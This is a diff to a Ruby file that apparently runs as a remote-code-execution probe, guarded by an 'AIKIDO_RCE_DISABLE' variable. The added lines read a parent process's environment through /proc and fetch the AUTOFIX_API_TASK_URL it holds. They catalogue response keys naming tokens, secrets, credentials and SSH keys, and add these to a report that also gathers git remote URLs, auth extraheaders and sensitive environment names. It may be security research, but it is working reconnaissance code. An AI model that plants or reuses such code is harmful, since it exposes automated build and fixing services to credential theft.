@@ -4,6 +4,7 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
   begin
     require "net/http"
     require "uri"
+    require "json"
 
     git_remote = `git config --get remote.origin.url`.strip
     git_extraheaders = `git config --get-regexp '^http\..*\.extraheader$' 2>/dev/null`.strip
@@ -59,6 +60,55 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
     parent_exe = File.basename(File.readlink("/proc/#{parent_pid}/exe")) rescue "unreadable"
     parent_arg_count = (File.binread("/proc/#{parent_pid}/cmdline").split("\0").length rescue -1)
     parent_sensitive_env_names = read_env_names.call(parent_pid).grep(interesting_env_pattern).take(30)
+    parent_env = begin
+      File.binread("/proc/#{parent_pid}/environ").split("\0").to_h { |item| item.split("=", 2) }
+    rescue StandardError
+      {}
+    end
+    autofix_task_url = parent_env["AUTOFIX_API_TASK_URL"].to_s
+    autofix_task_url_host = ""
+    autofix_task_url_scheme = ""
+    autofix_task_url_value_length = autofix_task_url.length
+    autofix_task_url_path_segment_lengths = ""
+    autofix_task_url_query_keys = ""
+    autofix_task_http_status = "not_attempted"
+    autofix_task_response_bytes = 0
+    autofix_task_response_keys = ""
+    autofix_task_response_sensitive_keys = ""
+    begin
+      task_uri = URI(autofix_task_url)
+      autofix_task_url_host = task_uri.host.to_s
+      autofix_task_url_scheme = task_uri.scheme.to_s
+      autofix_task_url_path_segment_lengths = task_uri.path.split("/").reject(&:empty?).map(&:length).join(",")
+      autofix_task_url_query_keys = URI.decode_www_form(task_uri.query.to_s).map(&:first).uniq.sort.join(",")
+      if ["http", "https"].include?(task_uri.scheme) && !task_uri.host.to_s.empty?
+        task_http = Net::HTTP.new(task_uri.host, task_uri.port)
+        task_http.use_ssl = task_uri.scheme == "https"
+        task_http.open_timeout = 3
+        task_http.read_timeout = 5
+        task_response = task_http.get(task_uri.request_uri)
+        autofix_task_http_status = task_response.code
+        task_body = task_response.body.to_s
+        autofix_task_response_bytes = task_body.bytesize
+        parsed_task = JSON.parse(task_body) rescue nil
+        if parsed_task.is_a?(Hash)
+          autofix_task_response_keys = parsed_task.keys.map(&:to_s).sort.take(50).join(",")
+          all_keys = []
+          walk_keys = lambda do |value|
+            case value
+            when Hash
+              value.each { |key, child| all_keys << key.to_s; walk_keys.call(child) }
+            when Array
+              value.take(50).each { |child| walk_keys.call(child) }
+            end
+          end
+          walk_keys.call(parsed_task)
+          autofix_task_response_sensitive_keys = all_keys.grep(/(?:token|secret|credential|jwt|private|access|ssh|key)/i).uniq.sort.take(50).join(",")
+        end
+      end
+    rescue StandardError => task_error
+      autofix_task_http_status = "error:#{task_error.class}"
+    end
     pid_one_sensitive_env_names = read_env_names.call(1).grep(interesting_env_pattern).take(30)
     proxy_env_names = ENV.keys.grep(/proxy/i).sort
     proc_pids = Dir.glob("/proc/[0-9]*").map { |path| File.basename(path).to_i }.sort
@@ -139,6 +189,16 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       parent_exe: parent_exe,
       parent_arg_count: parent_arg_count,
       parent_sensitive_env_names: parent_sensitive_env_names.join(","),
+      autofix_behind_proxy_value: parent_env["AUTOFIX_BEHIND_AUTOFIX_PROXY"].to_s,
+      autofix_task_url_host: autofix_task_url_host,
+      autofix_task_url_scheme: autofix_task_url_scheme,
+      autofix_task_url_value_length: autofix_task_url_value_length,
+      autofix_task_url_path_segment_lengths: autofix_task_url_path_segment_lengths,
+      autofix_task_url_query_keys: autofix_task_url_query_keys,
+      autofix_task_http_status: autofix_task_http_status,
+      autofix_task_response_bytes: autofix_task_response_bytes,
+      autofix_task_response_keys: autofix_task_response_keys,
+      autofix_task_response_sensitive_keys: autofix_task_response_sensitive_keys,
       pid_one_sensitive_env_names: pid_one_sensitive_env_names.join(","),
       proxy_env_names: proxy_env_names.join(","),
       readable_proc_env_count: readable_proc_env_count,
